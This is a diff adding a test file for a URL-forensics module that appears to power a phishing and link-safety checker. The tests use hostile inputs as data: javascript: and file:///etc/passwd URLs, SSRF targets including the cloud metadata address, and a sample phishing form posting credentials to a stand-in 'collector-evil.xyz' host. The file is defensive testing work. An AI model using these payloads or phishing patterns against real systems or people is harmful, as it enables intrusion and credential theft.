@@ -1,0 +1,146 @@
+import test from "node:test";
+import assert from "node:assert/strict";
+import {
+  detectPageTraps,
+  getRegistrableDomain,
+  isPrivateHost,
+  normalizeAndValidateUrl,
+  scoreForensics,
+} from "../convex/lib/forensics.ts";
+
+test("rejects dangerous non-HTTP(S) schemes", () => {
+  for (const badUrl of [
+    "javascript:alert(1)",
+    "data:text/html,<script>alert(1)</script>",
+    "file:///etc/passwd",
+    "ftp://example.com/file.zip",
+  ]) {
+    assert.throws(() => normalizeAndValidateUrl(badUrl));
+  }
+});
+
+test("blocks SSRF private, loopback, and cloud metadata hosts", () => {
+  for (const ssrfUrl of [
+    "http://localhost:3000",
+    "http://127.0.0.1/admin",
+    "http://169.254.169.254/latest/meta-data/",
+    "http://10.0.0.5/internal",
+    "http://192.168.1.1/",
+    "http://172.16.0.4/",
+    "http://[::1]:8080/",
+    "http://2130706433/",
+  ]) {
+    assert.throws(() => normalizeAndValidateUrl(ssrfUrl), `Should block ${ssrfUrl}`);
+  }
+  assert.equal(isPrivateHost("example.com"), false);
+  assert.equal(isPrivateHost("internal.local"), true);
+});
+
+test("extracts registrable domains including multi-part suffixes", () => {
+  assert.equal(getRegistrableDomain("www.stripe.com"), "stripe.com");
+  assert.equal(getRegistrableDomain("docs.convex.dev"), "convex.dev");
+  assert.equal(getRegistrableDomain("news.bbc.co.uk"), "bbc.co.uk");
+});
+
+test("scores established direct HTTPS domain as safe", () => {
+  const normalized = normalizeAndValidateUrl("https://stripe.com/payments");
+  const result = scoreForensics({
+    originalHost: normalized.originalHost,
+    finalHost: normalized.originalHost,
+    redirectChain: [normalized.normalizedUrl],
+    isHttps: normalized.isHttps,
+    hasPunycode: normalized.hasPunycode,
+    domainAgeDays: 4500,
+  });
+
+  assert.equal(result.verdict, "safe");
+  assert.equal(result.riskScore, 0);
+  assert.equal(result.brandImpersonated, undefined);
+});
+
+test("scores brand lookalike phishing URL with young domain and card trap as suspicious", () => {
+  const normalized = normalizeAndValidateUrl("https://usps-redelivery-fee.top/pay");
+  const result = scoreForensics({
+    originalHost: normalized.originalHost,
+    finalHost: normalized.originalHost,
+    redirectChain: [normalized.normalizedUrl],
+    isHttps: true,
+    hasPunycode: false,
+    domainAgeDays: 3,
+    detectedTraps: {
+      hasPasswordInput: false,
+      hasCardInput: true,
+      hasUrgencyLanguage: true,
+      externalFormAction: false,
+    },
+  });
+
+  assert.equal(result.verdict, "suspicious");
+  assert.equal(result.brandImpersonated, "USPS");
+  assert.ok(result.riskScore >= 80);
+});
+
+test("scores shortener redirecting to unrelated domain as suspicious", () => {
+  const result = scoreForensics({
+    originalHost: "bit.ly",
+    finalHost: "claim-reward.xyz",
+    redirectChain: [
+      "https://bit.ly/3xDemo",
+      "https://hop1.click/go",
+      "https://claim-reward.xyz/prize",
+    ],
+    isHttps: true,
+    hasPunycode: false,
+  });
+
+  assert.equal(result.verdict, "suspicious");
+  assert.ok(result.signals.some((s) => s.label === "Shortened link unmasked"));
+  assert.ok(result.signals.some((s) => s.label === "2 redirect hops"));
+});
+
+test("scores unencrypted HTTP and punycode lookalikes as suspicious", () => {
+  const httpNorm = normalizeAndValidateUrl("http://neverssl.com");
+  const httpResult = scoreForensics({
+    originalHost: httpNorm.originalHost,
+    finalHost: httpNorm.originalHost,
+    redirectChain: [httpNorm.normalizedUrl],
+    isHttps: httpNorm.isHttps,
+    hasPunycode: httpNorm.hasPunycode,
+  });
+  assert.equal(httpResult.verdict, "suspicious");
+
+  const punyNorm = normalizeAndValidateUrl("https://xn--pypal-4ve.com/login");
+  assert.equal(punyNorm.hasPunycode, true);
+  const punyResult = scoreForensics({
+    originalHost: punyNorm.originalHost,
+    finalHost: punyNorm.originalHost,
+    redirectChain: [punyNorm.normalizedUrl],
+    isHttps: punyNorm.isHttps,
+    hasPunycode: punyNorm.hasPunycode,
+  });
+  assert.equal(punyResult.verdict, "suspicious");
+});
+
+test("detectPageTraps flags credential/card forms, urgency copy, and external form actions", () => {
+  const trapHtml = `
+    <form action="https://collector-evil.xyz/steal" method="POST">
+      <p>Urgent action required: your account has been suspended. Enter credit card number and CVV.</p>
+      <input type="password" name="pw" />
+    </form>
+  `;
+  const traps = detectPageTraps(trapHtml, "usps-check.top");
+  assert.deepEqual(traps, {
+    hasPasswordInput: true,
+    hasCardInput: true,
+    hasUrgencyLanguage: true,
+    externalFormAction: true,
+  });
+
+  const benignHtml = `<main><h1>Welcome to Example</h1><p>Read our documentation.</p></main>`;
+  assert.deepEqual(detectPageTraps(benignHtml, "example.com"), {
+    hasPasswordInput: false,
+    hasCardInput: false,
+    hasUrgencyLanguage: false,
+    externalFormAction: false,
+  });
+});
